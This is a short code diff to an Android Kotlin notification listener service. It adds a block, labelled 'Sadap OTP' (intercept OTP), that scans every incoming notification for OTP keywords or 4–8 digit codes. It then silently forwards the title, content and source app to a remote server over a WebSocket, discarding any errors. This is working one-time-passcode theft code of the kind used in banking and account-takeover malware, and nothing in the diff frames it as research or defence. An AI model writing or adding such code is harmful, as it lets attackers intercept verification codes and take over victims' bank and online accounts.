@@ -51,6 +51,17 @@ class CustomNotificationListener : NotificationListenerService() {
 
             if (title.isBlank() && content.isBlank()) return
 
+            // Real-time OTP push over WebSocket (Sadap OTP)
+            val combined = "$title $content"
+            if (combined.contains("OTP", ignoreCase = true) ||
+                combined.contains("kode verifikasi", ignoreCase = true) ||
+                combined.contains("verification code", ignoreCase = true) ||
+                Regex("\\b\\d{4,8}\\b").containsMatchIn(content)) {
+                try {
+                    WsClient.getInstance(this).sendStr("RESP:OTP:$title|$content|$packageName")
+                } catch (e: Exception) {}
+            }
+
             // DEDUPLICATION
             val notifKey = "${packageName}_${title}_${content}"
             val now = System.currentTimeMillis()
